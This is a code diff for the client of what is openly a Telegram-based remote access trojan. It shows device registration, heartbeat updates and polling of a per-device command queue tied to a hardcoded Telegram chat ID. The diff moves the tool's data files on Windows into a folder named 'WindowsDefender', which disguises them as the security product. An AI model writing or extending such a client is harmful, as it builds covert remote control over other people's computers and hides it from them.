@@ -20,18 +20,26 @@ CHAT_ID = 1730885686
 DEVICE_ID = f"{platform.node()}_{socket.gethostname()}"
 SERVER_URL = "https://api.telegram.org"  # Commands will be in commands.json file
 
+# Use writable directory for data files
+if sys.platform == 'win32':
+    DATA_DIR = Path(os.getenv('APPDATA')) / "WindowsDefender"
+else:
+    DATA_DIR = Path.home() / ".telegram-rat"
+
+DATA_DIR.mkdir(parents=True, exist_ok=True)
+DEVICES_FILE = DATA_DIR / "devices.json"
+COMMANDS_FILE = DATA_DIR / "commands.json"
+
 bot = None
 
 def register_device():
     """Register this device to devices.json file"""
-    devices_file = Path("devices.json")
-
     try:
         # Read existing devices
         devices = {}
-        if devices_file.exists():
+        if DEVICES_FILE.exists():
             try:
-                devices = json.loads(devices_file.read_text())
+                devices = json.loads(DEVICES_FILE.read_text())
             except:
                 pass
 
@@ -44,7 +52,7 @@ def register_device():
         }
 
         # Write to file
-        devices_file.write_text(json.dumps(devices, indent=2))
+        DEVICES_FILE.write_text(json.dumps(devices, indent=2))
         print(f"✓ Device registered: {DEVICE_ID}")
     except Exception as e:
         print(f"✗ Registration failed: {e}")
@@ -55,21 +63,19 @@ def init_bot():
 
 def update_last_seen():
     """Update device status in devices.json file"""
-    devices_file = Path("devices.json")
-
     try:
         # Read existing devices
         devices = {}
-        if devices_file.exists():
+        if DEVICES_FILE.exists():
             try:
-                devices = json.loads(devices_file.read_text())
+                devices = json.loads(DEVICES_FILE.read_text())
             except:
                 pass
 
         # Update last seen for this device
         if DEVICE_ID in devices:
             devices[DEVICE_ID]["last_seen"] = datetime.now().isoformat()
-            devices_file.write_text(json.dumps(devices, indent=2))
+            DEVICES_FILE.write_text(json.dumps(devices, indent=2))
             # Only print every 10th heartbeat to reduce spam
             if int(time.time()) % 300 == 0:  # Every 5 minutes
                 print(f"✓ Heartbeat updated")
@@ -352,13 +358,12 @@ def execute_dj_effect(data):
 def check_commands():
     """Check for pending commands from local file"""
     # Bot writes commands to commands.json, client reads them
-    commands_file = Path("commands.json")
 
-    if not commands_file.exists():
+    if not COMMANDS_FILE.exists():
         return []
 
     try:
-        with open(commands_file, 'r') as f:
+        with open(COMMANDS_FILE, 'r') as f:
             all_commands = json.load(f)
 
         # Get commands for this device
@@ -374,20 +379,19 @@ def check_commands():
 
 def mark_command_done(command_index):
     """Mark command as completed in commands.json"""
-    commands_file = Path("commands.json")
 
-    if not commands_file.exists():
+    if not COMMANDS_FILE.exists():
         return
 
     try:
-        with open(commands_file, 'r') as f:
+        with open(COMMANDS_FILE, 'r') as f:
             all_commands = json.load(f)
 
         if DEVICE_ID in all_commands and command_index < len(all_commands[DEVICE_ID]):
             all_commands[DEVICE_ID][command_index]["status"] = "completed"
             all_commands[DEVICE_ID][command_index]["completed_at"] = datetime.now().isoformat()
 
-            with open(commands_file, 'w') as f:
+            with open(COMMANDS_FILE, 'w') as f:
                 json.dump(all_commands, f, indent=2)
 
             print(f"✓ Command marked as done: {command_index}")
